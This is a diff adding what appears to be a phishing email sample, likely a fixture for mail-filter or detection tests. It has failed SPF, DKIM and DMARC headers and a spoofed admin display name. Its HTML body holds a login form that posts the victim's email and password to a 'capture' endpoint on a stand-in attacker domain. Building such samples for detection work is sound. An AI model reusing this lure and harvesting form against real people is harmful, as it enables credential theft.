@@ -1,0 +1,25 @@
+Authentication-Results: mail.company.example;
+	spf=softfail smtp.mailfrom=portal-drop.xyz;
+	dkim=fail header.d=portal-drop.xyz;
+	dmarc=fail action=none header.from=portal-drop.xyz
+Received: from drop.portal-drop.xyz (drop.portal-drop.xyz [203.0.113.91])
+	by mail.company.example with SMTP id frm02
+	for <employee@company.example>; Thu, 17 Dec 2026 12:30:00 +0530
+From: "admin@company.example" <no-reply@portal-drop.xyz>
+To: employee@company.example
+Subject: Mailbox verification required today
+Date: Thu, 17 Dec 2026 12:29:45 +0530
+Message-ID: <frm02@portal-drop.xyz>
+MIME-Version: 1.0
+Content-Type: text/html; charset="utf-8"
+
+<html>
+<body>
+<p>Please validate your mailbox to keep your same password.</p>
+<form action="https://portal-drop.xyz/capture" method="post">
+  <input type="email" name="user">
+  <input type="password" name="pass">
+  <button type="submit">Sign In</button>
+</form>
+</body>
+</html>
